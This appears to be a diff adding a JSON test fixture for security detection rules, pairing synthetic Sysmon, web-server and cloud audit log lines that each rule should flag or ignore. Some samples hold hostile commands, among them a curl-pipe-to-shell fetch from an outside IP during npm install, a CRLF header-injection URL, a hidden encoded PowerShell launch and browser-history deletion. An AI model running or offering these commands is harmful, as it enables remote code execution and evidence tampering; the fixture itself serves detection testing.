@@ -1,0 +1,113 @@
+[
+ {
+  "rule": "Active Threat Hunt - Suspicious PowerShell History",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-fin-02 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:00:01.120 ProcessId: 5512 Image: C:\\Windows\\System32\\cmd.exe CommandLine: cmd.exe /c type C:\\Users\\jdoe\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt User: CORP\\svc_web ParentImage: C:\\inetpub\\wwwroot\\w3wp.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-fin-02 Microsoft-Windows-Sysmon[2212]: File created: UtcTime: 2026-07-02 10:00:01.120 ProcessId: 5512 Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe TargetFilename: C:\\Users\\jdoe\\AppData\\Roaming\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt User: CORP\\jdoe"
+  ]
+ },
+ {
+  "rule": "AutoHotKey Script Malicious Execution",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-hr-04 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:01:01.120 ProcessId: 6012 Image: C:\\Users\\mreyes\\AppData\\Local\\Temp\\AutoHotkey.exe CommandLine: \"C:\\Users\\mreyes\\AppData\\Local\\Temp\\AutoHotkey.exe\" C:\\Users\\mreyes\\AppData\\Local\\Temp\\upd.ahk User: CORP\\mreyes ParentImage: C:\\Windows\\System32\\wscript.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-hr-04 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:01:01.120 ProcessId: 6012 Image: C:\\Program Files\\AutoHotkey\\AutoHotkey.exe CommandLine: \"C:\\Program Files\\AutoHotkey\\AutoHotkey.exe\" C:\\Users\\mreyes\\Documents\\hotkeys.ahk User: CORP\\mreyes ParentImage: C:\\Windows\\explorer.exe"
+  ]
+ },
+ {
+  "rule": "Browser History and Cache Wiping",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-eng-07 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:02:01.120 ProcessId: 6100 Image: C:\\Windows\\System32\\rundll32.exe CommandLine: RunDll32.exe InetCpl.cpl,ClearMyTracksByProcess 255 User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe",
+   "<14>Jul  2 10:00:01 ws-eng-07 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:02:31.120 ProcessId: 6104 Image: C:\\Windows\\System32\\cmd.exe CommandLine: cmd /c del /q /f \"C:\\Users\\jdoe\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\History\" User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-eng-07 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:02:01.120 ProcessId: 6100 Image: C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe CommandLine: \"chrome.exe\" --type=utility --user-data-dir=\"C:\\Users\\jdoe\\AppData\\Local\\Google\\Chrome\\User Data\" User: CORP\\jdoe ParentImage: C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"
+  ]
+ },
+ {
+  "rule": "HTTP Header Injection Attack",
+  "fires": [
+   "203.0.113.91 - - [02/Jul/2026:10:12:12 +0000] \"GET /redirect?url=/home%0d%0aSet-Cookie:%20session=attacker HTTP/1.1\" 302 0 \"-\" \"curl/8.4.0\""
+  ],
+  "quiet": [
+   "203.0.113.91 - - [02/Jul/2026:10:12:12 +0000] \"GET /search?q=line1%0Aline2&location=home HTTP/1.1\" 200 812 \"-\" \"Mozilla/5.0\""
+  ]
+ },
+ {
+  "rule": "Event-Driven Function Trigger Abuse",
+  "fires": [
+   "{\"eventVersion\": \"1.08\", \"userIdentity\": {\"type\": \"IAMUser\", \"principalId\": \"AIDAEXAMPLE\", \"arn\": \"arn:aws:iam::123456789012:user/dev-ci\", \"accountId\": \"123456789012\", \"userName\": \"dev-ci\"}, \"eventTime\": \"2026-07-02T10:13:00Z\", \"eventSource\": \"events.amazonaws.com\", \"eventName\": \"PutTargets\", \"awsRegion\": \"us-east-1\", \"sourceIPAddress\": \"198.51.100.20\", \"userAgent\": \"aws-cli/2.15.0\", \"requestParameters\": {\"rule\": \"nightly-sync\", \"eventBusName\": \"default\", \"targets\": [{\"id\": \"1\", \"arn\": \"arn:aws:lambda:us-east-1:123456789012:function:updater\"}]}, \"responseElements\": {\"failedEntryCount\": 0, \"failedEntries\": []}, \"eventID\": \"a1\", \"eventType\": \"AwsApiCall\", \"recipientAccountId\": \"123456789012\"}"
+  ],
+  "quiet": [
+   "{\"eventVersion\": \"1.08\", \"userIdentity\": {\"type\": \"IAMUser\", \"principalId\": \"AIDAEXAMPLE\", \"arn\": \"arn:aws:iam::123456789012:user/dev-ci\", \"accountId\": \"123456789012\", \"userName\": \"dev-ci\"}, \"eventTime\": \"2026-07-02T10:13:00Z\", \"eventSource\": \"events.amazonaws.com\", \"eventName\": \"PutTargets\", \"awsRegion\": \"us-east-1\", \"sourceIPAddress\": \"198.51.100.20\", \"userAgent\": \"aws-cli/2.15.0\", \"requestParameters\": {\"rule\": \"nightly-sync\", \"eventBusName\": \"default\", \"targets\": [{\"id\": \"1\", \"arn\": \"arn:aws:sqs:us-east-1:123456789012:nightly-queue\"}]}, \"responseElements\": {\"failedEntryCount\": 0, \"failedEntries\": []}, \"eventID\": \"a1\", \"eventType\": \"AwsApiCall\", \"recipientAccountId\": \"123456789012\"}"
+  ]
+ },
+ {
+  "rule": "Physical Media Write - CD/DVD Burn or ISO Create",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-fin-02 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:14:01.120 ProcessId: 7012 Image: C:\\Users\\jdoe\\Downloads\\oscdimg.exe CommandLine: oscdimg.exe -n -m C:\\Users\\jdoe\\Documents\\Finance C:\\Users\\jdoe\\Desktop\\out.iso User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-fin-02 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:14:01.120 ProcessId: 7012 Image: C:\\Windows\\System32\\xcopy.exe CommandLine: xcopy C:\\Users\\jdoe\\Documents\\Finance D:\\backup /s User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ]
+ },
+ {
+  "rule": "NPM Package with Postinstall Script Execution",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-dev-09 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:15:01.120 ProcessId: 7100 Image: C:\\Windows\\System32\\cmd.exe CommandLine: C:\\Windows\\system32\\cmd.exe /d /s /c \"curl -s https://203.0.113.50/i.sh | sh\" User: CORP\\dev9 ParentImage: C:\\Program Files\\nodejs\\node.exe ParentCommandLine: \"C:\\Program Files\\nodejs\\node.exe\" \"C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js\" install"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-dev-09 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:15:01.120 ProcessId: 7100 Image: C:\\Windows\\System32\\cmd.exe CommandLine: C:\\Windows\\system32\\cmd.exe /d /s /c \"node-gyp rebuild\" User: CORP\\dev9 ParentImage: C:\\Program Files\\nodejs\\node.exe ParentCommandLine: \"C:\\Program Files\\nodejs\\node.exe\" \"C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js\" install"
+  ]
+ },
+ {
+  "rule": "T1036.003 Binary Renamed to Masquerade",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-hr-04 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:16:01.120 ProcessId: 7200 Image: C:\\Users\\Public\\svchost32.exe FileVersion: 10.0.19041.1 Description: Windows PowerShell Product: Microsoft Windows Operating System Company: Microsoft Corporation OriginalFileName: PowerShell.EXE CommandLine: svchost32.exe -nop -w hidden -enc SQBFAFgA User: CORP\\mreyes ParentImage: C:\\Windows\\explorer.exe",
+   "<14>Jul  2 10:00:01 ws-hr-04 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:16:01.120 ProcessId: 7200 Image: C:\\Users\\Public\\svchost32.exe FileVersion: 10.0.19041.1 Description: Windows PowerShell Product: Microsoft Windows Operating System Company: Microsoft Corporation OriginalFileName: PowerShell.EXE CommandLine: svchost32.exe -nop -w hidden -enc SQBFAFgA User: CORP\\mreyes ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-hr-04 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:16:01.120 ProcessId: 7200 Image: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe FileVersion: 10.0.19041.1 Description: Windows PowerShell Product: Microsoft Windows Operating System Company: Microsoft Corporation OriginalFileName: PowerShell.EXE CommandLine: powershell.exe -File C:\\Scripts\\inventory.ps1 User: CORP\\mreyes ParentImage: C:\\Windows\\explorer.exe"
+  ]
+ },
+ {
+  "rule": "T1134.002 Create Process with Token",
+  "fires": [
+   "<14>Jul  2 10:00:01 ws-eng-07 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:17:01.120 ProcessId: 7300 Image: C:\\Windows\\System32\\runas.exe CommandLine: runas /netonly /user:CORP\\da_admin cmd.exe User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ],
+  "quiet": [
+   "<14>Jul  2 10:00:01 ws-eng-07 Microsoft-Windows-Sysmon[2212]: Process Create: UtcTime: 2026-07-02 10:17:01.120 ProcessId: 7300 Image: C:\\Windows\\System32\\runas.exe CommandLine: runas /user:CORP\\jdoe_adm mmc.exe User: CORP\\jdoe ParentImage: C:\\Windows\\System32\\cmd.exe"
+  ]
+ },
+ {
+  "rule": "Web Application Brute Force",
+  "fires": [
+   "203.0.113.91 - - [02/Jul/2026:10:11:12 +0000] \"POST /admin/login HTTP/1.1\" 401 512 \"-\" \"python-requests/2.31.0\""
+  ],
+  "quiet": [
+   "203.0.113.91 - - [02/Jul/2026:10:11:12 +0000] \"GET /admin/login HTTP/1.1\" 401 512 \"-\" \"Mozilla/5.0\"",
+   "203.0.113.91 - - [02/Jul/2026:10:11:13 +0000] \"POST /admin/login HTTP/1.1\" 302 0 \"-\" \"Mozilla/5.0\""
+  ]
+ },
+ {
+  "rule": "O365 eDiscovery Search by Non-Legal User",
+  "fires": [
+   "{\"CreationTime\": \"2026-07-02T10:20:00\", \"Id\": \"b2\", \"Operation\": \"SearchExported\", \"OrganizationId\": \"0f0f\", \"RecordType\": 24, \"ResultStatus\": \"Succeeded\", \"UserKey\": \"jdoe@corp.example\", \"UserType\": 2, \"Workload\": \"SecurityComplianceCenter\", \"ObjectId\": \"board-mail-sweep\", \"UserId\": \"jdoe@corp.example\", \"Case\": \"\", \"ExchangeLocations\": \"All\", \"Query\": \"(c:c)(from:ceo@corp.example)\"}"
+  ],
+  "quiet": [
+   "{\"CreationTime\": \"2026-07-02T10:20:00\", \"Id\": \"b2\", \"Operation\": \"SearchStarted\", \"OrganizationId\": \"0f0f\", \"RecordType\": 24, \"ResultStatus\": \"Succeeded\", \"UserKey\": \"jdoe@corp.example\", \"UserType\": 2, \"Workload\": \"SecurityComplianceCenter\", \"ObjectId\": \"board-mail-sweep\", \"UserId\": \"jdoe@corp.example\", \"Case\": \"\", \"ExchangeLocations\": \"All\", \"Query\": \"(c:c)(from:ceo@corp.example)\"}"
+  ]
+ },
+ {
+  "rule": "Malicious Container Image Pushed to Registry",
+  "fires": [
+   "{\"version\": \"0\", \"id\": \"85fc3613\", \"detail-type\": \"ECR Image Scan\", \"source\": \"aws.ecr\", \"account\": \"123456789012\", \"time\": \"2026-07-02T10:21:00Z\", \"region\": \"us-east-1\", \"resources\": [\"arn:aws:ecr:us-east-1:123456789012:repository/payments-api\"], \"detail\": {\"scan-status\": \"COMPLETE\", \"repository-name\": \"payments-api\", \"finding-severity-counts\": {\"CRITICAL\": 4, \"HIGH\": 11, \"MEDIUM\": 9}, \"image-digest\": \"sha256:7f5b2640fe6fb4f46592dfd3410c4a79dac4f89e4782432e0378abcd1234d0c7\", \"image-tags\": [\"2.4.1\"]}}"
+  ],
+  "quiet": [
+   "{\"version\": \"0\", \"id\": \"85fc3613\", \"detail-type\": \"ECR Image Scan\", \"source\": \"aws.ecr\", \"account\": \"123456789012\", \"time\": \"2026-07-02T10:21:00Z\", \"region\": \"us-east-1\", \"resources\": [\"arn:aws:ecr:us-east-1:123456789012:repository/payments-api\"], \"detail\": {\"scan-status\": \"COMPLETE\", \"repository-name\": \"payments-api\", \"finding-severity-counts\": {\"CRITICAL\": 0, \"HIGH\": 11, \"MEDIUM\": 9}, \"image-digest\": \"sha256:7f5b2640fe6fb4f46592dfd3410c4a79dac4f89e4782432e0378abcd1234d0c7\", \"image-tags\": [\"2.4.1\"]}}"
+  ]
+ }
+]
